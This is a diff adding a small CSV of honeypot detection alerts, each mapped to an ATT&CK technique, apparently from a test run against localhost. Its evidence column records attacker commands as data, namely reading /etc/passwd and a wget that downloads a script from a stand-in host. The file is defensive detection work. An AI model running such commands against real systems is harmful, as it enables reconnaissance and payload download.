@@ -1,0 +1,5 @@
+time,rule,name,technique,severity,src_ip,evidence
+2027-01-02T19:37:42.054055Z,R1,Password guessing,T1110.001,Medium,127.0.0.1,cowrie.login.failed
+2027-01-02T19:37:44.193730Z,R2,Login success after failures,T1110,High,127.0.0.1,cowrie.login.success
+2027-01-02T19:37:44.314327Z,R3,System discovery,T1082 / T1033,Medium,127.0.0.1,cat /etc/passwd
+2027-01-02T19:37:44.375345Z,R4,Tool download attempt,T1105,High,127.0.0.1,wget http://192.0.2.1/test.sh
